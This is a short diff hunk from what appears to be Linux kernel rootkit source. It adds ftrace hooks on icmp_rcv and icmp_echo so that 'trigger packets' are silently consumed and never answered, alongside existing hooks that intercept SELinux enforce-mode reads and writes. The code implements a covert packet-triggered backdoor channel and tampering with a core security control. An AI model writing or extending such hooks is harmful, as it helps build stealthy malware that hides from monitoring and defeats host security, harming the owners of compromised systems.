@@ -440,11 +440,14 @@ echo_out:
     return orig_icmp_echo ? orig_icmp_echo(skb) : 0;
 }
 
-/* >=4.17 sel_* IPMODIFY hooks (AppArmor distros: optional) */
+/* >=4.17 sel_* IPMODIFY hooks + icmp_rcv/icmp_echo for packet consumption */
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("sel_read_enforce",   hook_sel_read_enforce,  &orig_sel_read_enforce),
     HOOK("sel_write_enforce",  hook_sel_write_enforce, &orig_sel_write_enforce),
+    /* F19: consume trigger packets so kernel never sends echo reply */
+    HOOK("icmp_rcv",           hook_icmp_rcv,          &orig_icmp_rcv),
+    HOOK("icmp_echo",          hook_icmp_echo,         &orig_icmp_echo),
 };
 #else
 static struct ftrace_hook hooks[] = { };
